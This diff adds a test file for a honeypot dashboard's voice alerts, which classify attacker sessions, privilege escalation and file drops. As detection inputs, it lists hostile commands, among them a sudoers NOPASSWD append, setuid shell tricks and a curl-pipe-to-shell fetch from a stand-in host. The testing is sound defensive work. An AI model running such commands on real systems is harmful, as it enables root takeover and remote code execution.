@@ -1,0 +1,163 @@
+import { describe, expect, it } from "vitest"
+import type { LiveEvent } from "@/lib/live"
+import { translator } from "@/lib/i18n"
+import {
+  classifyVoice,
+  commandWords,
+  DEFAULT_VOICE_SETTINGS,
+  parseVoiceSettings,
+  regionNamer,
+  voiceHit,
+  VoiceQueue,
+  voiceText,
+  type VoiceHit,
+  type VoiceTrigger,
+} from "@/lib/voice"
+import type { GideonEvent } from "@/lib/types"
+import { ATTR_BREAK, BINARY, PAYLOADS, SCRIPT, evilEvent } from "./payloads"
+
+const en = translator("en")
+const zh = translator("zh")
+const names = regionNamer("en-US")
+
+const live = (over: Partial<GideonEvent> = {}, geo?: LiveEvent["geo"], extra?: Record<string, unknown>): LiveEvent => ({
+  event: { ...evilEvent(), Status: "Interaction", Command: "", Kind: "SSH", Protocol: "SSH", ...over },
+  ...(geo ? { geo } : {}),
+  ...(extra ? { extra } : {}),
+})
+const triggers = (e: LiveEvent) => [...classifyVoice(e)].sort()
+
+describe("voice settings", () => {
+  it("are off by default, and anything unreadable stays off", () => {
+    expect(DEFAULT_VOICE_SETTINGS.enabled).toBe(false)
+    for (const raw of [null, undefined, "", "{", "[]", "null", '"on"', '{"enabled":"true"}', '{"enabled":1}']) {
+      expect(parseVoiceSettings(raw).enabled, String(raw)).toBe(false)
+    }
+  })
+
+  it("keep valid saved values and clamp the volume", () => {
+    const s = parseVoiceSettings(JSON.stringify({ enabled: true, muted: true, volume: 7, triggers: { session: false, privesc: "no" } }))
+    expect(s).toEqual({ enabled: true, muted: true, volume: 1, triggers: { session: false, privesc: true, fileDrop: true } })
+    expect(parseVoiceSettings('{"volume":-1}').volume).toBe(0)
+    expect(parseVoiceSettings('{"volume":"loud"}').volume).toBe(DEFAULT_VOICE_SETTINGS.volume)
+  })
+})
+
+describe("classifyVoice", () => {
+  it("flags a new session", () => {
+    expect(triggers(live({ Status: "Start" }))).toEqual(["session"])
+    expect(triggers(live({ Status: "End" }))).toEqual([])
+  })
+
+  it("flags privilege escalation from the literal keyword lists", () => {
+    for (const cmd of ["sudo -i", "su -", "su root", "/usr/bin/sudo id", "echo pw | sudo -S id", "chmod +s /bin/bash", "chmod  u+s /tmp/x", "chmod 4755 /tmp/sh", "passwd root", "pkexec /bin/sh", "doas sh", "echo 'x ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers", "ls; sudo su"]) {
+      expect(triggers(live({ Command: cmd })), cmd).toContain("privesc")
+    }
+    for (const cmd of ["ls -la", "cat /etc/passwd", "chmod +x x.sh", "sudoku", "echo superuser", "grep su /etc/group", "uname -a"]) {
+      expect(triggers(live({ Command: cmd })), cmd).not.toContain("privesc")
+    }
+  })
+
+  it("flags file drops: download commands now, a dropped-file field later", () => {
+    for (const cmd of ["wget http://files.example.net/x.sh", "curl -O http://files.example.net/x", "cd /tmp && busybox wget http://files.example.net/a", "tftp -g -r x 192.0.2.9", "scp user@192.0.2.9:x .", "sh -c 'curl -s http://files.example.net/a | sh'", "sudo wget http://files.example.net/a"]) {
+      expect(triggers(live({ Command: cmd })), cmd).toContain("fileDrop")
+    }
+    for (const cmd of ["cat wget.log", "echo curl", "ls /usr/bin/scp"]) {
+      expect(triggers(live({ Command: cmd })), cmd).not.toContain("fileDrop")
+    }
+    expect(triggers(live({}, undefined, { DroppedFileSha256: "ab".repeat(32) }))).toEqual(["fileDrop"])
+    expect(triggers(live({}, undefined, { DroppedFileSha256: "" }))).toEqual([])
+    expect(triggers(live({}, undefined, { SomethingElse: "x" }))).toEqual([])
+  })
+
+  it("can match several triggers at once", () => {
+    expect(triggers(live({ Status: "Start", Command: "sudo wget http://files.example.net/a" }))).toEqual(["fileDrop", "privesc", "session"])
+  })
+
+  it("reads command words, not arguments", () => {
+    expect([...commandWords("cd /tmp; /usr/bin/wget x && FOO=1 nohup ./run -d")]).toEqual(["cd", "wget", "nohup", "run"])
+  })
+})
+
+describe("voice templating", () => {
+  const one = (trigger: VoiceTrigger, hit: Omit<VoiceHit, "trigger"> = {}) => ({ trigger, count: 1, hit: { trigger, ...hit } })
+
+  it("speaks fixed phrases with only a known protocol and country", () => {
+    expect(voiceText(one("session", { kind: "SSH-LLM", country: "DE" }), en, names)).toBe("New SSH LLM session from Germany")
+    expect(voiceText(one("session", { kind: "TELNET" }), en, names)).toBe("New TELNET session")
+    expect(voiceText(one("session"), en, names)).toBe("New session")
+    expect(voiceText(one("privesc", { kind: "SSH" }), en, names)).toBe("Privilege escalation attempt on SSH")
+    expect(voiceText(one("fileDrop", { kind: "SSH" }), en, names)).toBe("File drop attempt on SSH")
+    expect(voiceText({ trigger: "session", count: 5, hit: { trigger: "session" } }, en, names)).toBe("5 new sessions")
+    expect(voiceText({ trigger: "privesc", count: 2, hit: { trigger: "privesc" } }, en, names)).toBe("2 privilege escalation attempts")
+    expect(voiceText(one("session", { kind: "SSH", country: "DE" }), zh, regionNamer("zh-CN"))).toBe("来自德国的新 SSH 会话")
+  })
+
+  it("never speaks attacker-controlled text", () => {
+    const evil = (s: string): LiveEvent => ({
+      event: {
+        ...evilEvent({ Command: `sudo ${s}`, User: s, Password: s, SourceIp: s, Description: s, RequestURI: s, UserAgent: s }),
+        Status: "Start",
+        Kind: s, // not a known kind
+      },
+      geo: { country: s, countryName: s, asn: s },
+      extra: { DroppedFile: s },
+    })
+    for (const s of [...PAYLOADS, BINARY, "Germany", "root", "203.0.113.9", "Mallory says hello"]) {
+      const e = evil(s)
+      for (const trigger of classifyVoice(e)) {
+        const text = voiceText({ trigger, count: 1, hit: voiceHit(trigger, e) }, en, names)
+        expect(["New session", "Privilege escalation attempt", "File drop attempt"], s).toContain(text)
+      }
+    }
+    // A known kind and a real code are kept; everything else about the event is dropped.
+    const hit = voiceHit("session", { event: { ...evilEvent({ Command: SCRIPT }), Kind: "SSH" }, geo: { country: "FR", countryName: ATTR_BREAK } })
+    expect(hit).toEqual({ trigger: "session", kind: "SSH", country: "FR" })
+  })
+
+  it("drops a country name that isn't a plain name", () => {
+    expect(voiceText(one("session", { kind: "SSH", country: "DE" }), en, () => SCRIPT)).toBe("New SSH session")
+    expect(voiceText(one("session", { kind: "SSH", country: "DE" }), en, () => undefined)).toBe("New SSH session")
+    expect(voiceText(one("session", { kind: "SSH", country: "<b>" }), en, () => "Somewhere")).toBe("New SSH session")
+  })
+})
+
+describe("VoiceQueue", () => {
+  const hit = (trigger: VoiceTrigger): VoiceHit => ({ trigger, kind: "SSH", country: "DE" })
+
+  it("speaks the first alert at once, then at most one per 5 s, coalescing bursts", () => {
+    const q = new VoiceQueue()
+    q.add(hit("session"), 0)
+    expect(q.take(0)).toEqual({ trigger: "session", count: 1, hit: hit("session") })
+    for (let i = 1; i <= 4; i++) q.add(hit("session"), i * 100)
+    expect(q.size).toBe(1)
+    expect(q.take(1000)).toBeNull()
+    expect(q.dueAt()).toBe(5000)
+    expect(q.take(4999)).toBeNull()
+    expect(q.take(5000)).toMatchObject({ trigger: "session", count: 4 })
+    expect(q.take(20_000)).toBeNull()
+    expect(q.dueAt()).toBeNull()
+  })
+
+  it("stays bounded (one entry per trigger) and speaks the most urgent first", () => {
+    const q = new VoiceQueue()
+    q.take(0)
+    for (let i = 0; i < 10_000; i++) q.add(hit((["session", "fileDrop", "privesc"] as const)[i % 3]), 0)
+    expect(q.size).toBe(3)
+    expect(q.take(5000)?.trigger).toBe("privesc")
+    expect(q.take(9000)).toBeNull()
+    expect(q.take(10_000)?.trigger).toBe("fileDrop")
+    expect(q.take(15_000)).toMatchObject({ trigger: "session", count: 3334 })
+  })
+
+  it("drops alerts that waited too long, and clears", () => {
+    const q = new VoiceQueue({ minGapMs: 5000, maxAgeMs: 30_000 })
+    q.add(hit("session"), 0)
+    q.take(0)
+    q.add(hit("privesc"), 1000)
+    expect(q.take(40_000)).toBeNull()
+    q.add(hit("session"), 41_000)
+    q.clear()
+    expect(q.size).toBe(0)
+  })
+})
